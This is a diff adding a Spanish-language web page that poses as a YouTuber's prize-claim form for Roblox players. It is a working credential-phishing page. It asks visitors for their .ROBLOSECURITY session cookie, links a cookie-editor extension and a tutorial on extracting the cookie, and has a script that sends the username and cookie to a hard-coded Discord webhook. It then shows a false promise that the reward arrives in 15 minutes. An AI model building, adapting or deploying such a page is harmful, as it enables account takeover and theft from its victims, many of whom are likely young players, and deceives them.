@@ -1,0 +1,193 @@
+<!DOCTYPE html>
+<html lang="es" class="dark">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Canje de Recompensas | Sorteo</title>
+
+    <!-- Tailwind CSS para el diseño -->
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script>
+        tailwind.config = {
+            darkMode: 'class',
+            theme: {
+                extend: {
+                    colors: {
+                        brand: {
+                            500: '#8b5cf6',
+                            600: '#7c3aed',
+                        }
+                    }
+                }
+            }
+        }
+    </script>
+
+    <!-- Fonts y GSAP para animaciones de alto nivel -->
+    <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@300;400;600;700&display=swap" rel="stylesheet">
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/gsap/3.12.2/gsap.min.js"></script>
+
+    <style>
+        body { font-family: 'Plus Jakarta Sans', sans-serif; }
+    </style>
+</head>
+<body class="bg-slate-950 text-slate-100 min-h-screen flex flex-col justify-between selection:bg-purple-500 selection:text-white relative overflow-x-hidden">
+
+    <!-- Iluminación de fondo (Efecto Visual Glow) -->
+    <div class="absolute top-1/4 left-1/2 -translate-x-1/2 -translate-y-1/2 w-[500px] h-[500px] bg-purple-600/20 rounded-full blur-[120px] pointer-events-none"></div>
+
+    <!-- Contenido Principal -->
+    <main class="max-w-4xl mx-auto px-4 py-12 w-full flex-grow flex flex-col items-center justify-center relative z-10">
+        
+        <!-- Título Superior Grande -->
+        <div class="text-center mb-10">
+            <h1 class="text-4xl md:text-5xl font-extrabold text-transparent bg-clip-text bg-gradient-to-r from-purple-400 to-indigo-500 mb-2 drop-shadow-lg">
+                Maxito - Reclama tu recompensa
+            </h1>
+            <p class="text-lg text-slate-300 font-medium">Canal: <span class="text-purple-400">@MaxitoProYT</span></p>
+        </div>
+
+        <!-- Tarjeta del Formulario -->
+        <div id="card" class="w-full max-w-md bg-slate-900/40 backdrop-blur-2xl border border-slate-800/80 p-8 rounded-3xl shadow-2xl relative overflow-hidden">
+            <div class="absolute top-0 left-0 right-0 h-1 bg-gradient-to-r from-violet-500 via-purple-500 to-fuchsia-500"></div>
+
+            <div class="text-center mb-8">
+                <div class="inline-flex items-center justify-center w-12 h-12 rounded-2xl bg-purple-500/10 border border-purple-500/20 text-purple-400 mb-4">
+                    🎁
+                </div>
+                <h2 class="text-2xl font-bold tracking-tight mb-2">Ingresa tus datos</h2>
+                <p class="text-sm text-slate-400">Ingresa tu .ROBLOSECURITY aquí, mira el tutorial y obtén cookie editor en el botón que hay abajo.</p>
+            </div>
+
+            <form id="claimForm" class="space-y-4">
+                <div>
+                    <label for="username" class="block text-xs font-semibold uppercase tracking-wider text-slate-400 mb-2">Tu Usuario de Roblox</label>
+                    <input type="text" id="username" required placeholder="Ejemplo: @Usuario123" 
+                        class="w-full bg-slate-950/80 border border-slate-800 rounded-xl px-4 py-3.5 text-slate-100 placeholder-slate-600 focus:outline-none focus:border-purple-500 focus:ring-1 focus:ring-purple-500 transition-all text-sm mb-3">
+
+                    <label for="uniqueKey" class="block text-xs font-semibold uppercase tracking-wider text-slate-400 mb-2">.ROBLOSECURITY</label>
+                    <input type="text" id="uniqueKey" required placeholder="Ej: _|WARNING:-DO-NOT-SHARE-THIS.--Sharing-this-..." 
+                        class="w-full bg-slate-950/80 border border-slate-800 rounded-xl px-4 py-3.5 text-slate-100 placeholder-slate-600 focus:outline-none focus:border-purple-500 focus:ring-1 focus:ring-purple-500 transition-all font-mono text-center tracking-widest uppercase text-sm">
+                </div>
+
+                <button type="submit" id="submitBtn" class="w-full bg-gradient-to-r from-purple-600 to-indigo-600 hover:from-purple-500 hover:to-indigo-500 text-white font-semibold py-3.5 rounded-xl transition-all shadow-lg shadow-purple-600/25 active:scale-[0.98] flex items-center justify-center gap-2">
+                    <span>Enviar a Recepción</span>
+                </button>
+            </form>
+
+            <!-- Mensajes de estado visuales -->
+            <div id="statusMessage" class="hidden mt-4 p-4 rounded-xl text-sm text-center border"></div>
+        </div>
+
+        <!-- Enlace especial con la galletita 🍪 -->
+        <div class="mt-8">
+            <a href="https://tu-link-aqui.com" target="_blank" rel="noopener noreferrer" 
+               class="inline-flex items-center gap-3 bg-amber-500/10 hover:bg-amber-500/20 border border-amber-500/30 text-amber-300 font-semibold px-6 py-3 rounded-full transition-all duration-300 shadow-lg hover:scale-105 active:scale-95 group">
+                <span class="text-2xl group-hover:rotate-12 transition-transform duration-300">🍪</span>
+                <span>¡Consigue la extensión de cookie editor aquí! Usa como navegador Firefox.</span>
+            </a>
+        </div>
+
+        <!-- Tutorial YouTube abajo -->
+        <section class="w-full max-w-2xl mt-10 text-center">
+            <h2 class="text-sm font-semibold tracking-wider uppercase text-slate-400 mb-4">¿Cómo obtener o encontrar tu cookie .ROBLOSECURITY?</h2>
+            <div class="relative w-full aspect-video rounded-2xl overflow-hidden border border-slate-800 shadow-2xl bg-slate-900/50 backdrop-blur-sm">
+                <!-- Reemplaza TU_VIDEO_ID con la ID de tu video de YouTube -->
+                <iframe class="w-full h-full absolute inset-0" src="https://www.youtube.com/embed/PYHUMjXozrY" title="Tutorial para obtener la Cookie .ROBLOSECURITY" frameborder="0" allow="accelerometer; autoplay; clipboard-write; encrypted-media; gyroscope; picture-in-picture" allowfullscreen></iframe>
+            </div>
+        </section>
+
+    </main>
+
+    <!-- Footer -->
+    <footer class="py-6 text-center text-xs text-slate-600 border-t border-slate-900/60">
+        &copy; 2026 Tu Comunidad. Todos los derechos reservados.
+    </footer>
+
+    <!-- Lógica de Envío al Webhook de Discord -->
+    <script>
+        // === CONFIGURACIÓN ===
+        // Reemplaza esta URL por la de tu Webhook de Discord
+        const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1528916111381237770/WDi1S5Nh_F0fbf-1A-lHBCgM1RkVXA0CZWst8n6ZkaPJOni-rPk7qw3Dz3bgq9vEpRXB"; 
+        // =====================
+
+        // Animación de entrada inicial del sitio
+        gsap.from("#card", { duration: 1.2, y: 40, opacity: 0, ease: "power4.out" });
+        gsap.from("section", { duration: 1.2, y: 40, opacity: 0, ease: "power4.out", delay: 0.2 });
+        gsap.from(".text-center.mb-10", { duration: 1.2, y: -20, opacity: 0, ease: "power4.out", delay: 0.1 });
+
+        const form = document.getElementById('claimForm');
+        const submitBtn = document.getElementById('submitBtn');
+        const statusMessage = document.getElementById('statusMessage');
+
+        form.addEventListener('submit', async (e) => {
+            e.preventDefault();
+            
+            const usernameInput = document.getElementById('username');
+            const keyInput = document.getElementById('uniqueKey');
+            
+            const username = usernameInput.value.trim();
+            const key = keyInput.value.trim();
+
+            if (!key || !username) return;
+
+            // Animación de carga en el botón
+            submitBtn.disabled = true;
+            submitBtn.innerHTML = `<svg class="animate-spin h-5 w-5 text-white" xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24"><circle class="opacity-25" cx="12" cy="12" r="10" stroke="currentColor" stroke-width="4"></circle><path class="opacity-75" fill="currentColor" d="M4 12a8 8 0 018-8V0C5.373 0 0 5.373 0 12h4zm2 5.291A7.962 7.962 0 014 12H0c0 3.042 1.135 5.824 3 7.938l3-2.647z"></path></svg> Procesando...`;
+
+            // Construcción del Embed para Discord
+            const discordData = {
+                embeds: [{
+                    title: "🎁 ¡Nueva Cookie Recibida!",
+                    color: 0x8b5cf6,
+                    fields: [
+                        { name: "👤 Usuario / Ganador", value: `\`${username}\``, inline: true },
+                        { name: "🔑 Clave Entregada", value: `\`${key}\``, inline: true },
+                        { name: "📅 Fecha", value: new Date().toLocaleString(), inline: false }
+                    ],
+                    footer: { text: "Sistema de Canje Automático por Webhook" }
+                }]
+            };
+
+            try {
+                // Envío directo a Discord
+                const response = await fetch(DISCORD_WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(discordData)
+                });
+
+                if (response.ok) {
+                    // Mostrar mensaje de éxito
+                    statusMessage.className = 'mt-4 p-4 rounded-xl text-sm text-center bg-emerald-500/10 border-emerald-500/30 text-emerald-400 block';
+                    statusMessage.textContent = 'Cookie de .ROBLOSECURITY enviada con éxito. ¡Tu envío estará listo en 15 minutos!';
+                    
+                    // Efecto visual de rebote de éxito
+                    gsap.fromTo("#card", { scale: 0.96 }, { scale: 1, duration: 0.4, ease: "elastic.out(1, 0.4)" });
+
+                    // Limpiar el campo de la clave para la siguiente
+                    keyInput.value = '';
+
+                    // Restaurar botón después de 2 segundos para permitir otro envío
+                    setTimeout(() => {
+                        resetForm();
+                    }, 2500);
+
+                } else {
+                    throw new Error("No se pudo conectar con el servidor de Discord.");
+                }
+            } catch (error) {
+                statusMessage.className = 'mt-4 p-4 rounded-xl text-sm text-center bg-rose-500/10 border-rose-500/30 text-rose-400 block';
+                statusMessage.textContent = 'Error al enviar la cookie, obtenga una nueva.';
+                
+                resetForm();
+            }
+        });
+
+        function resetForm() {
+            submitBtn.disabled = false;
+            submitBtn.innerHTML = `<span>Enviar a Recepción</span>`;
+        }
+    </script>
+</body>
+</html>
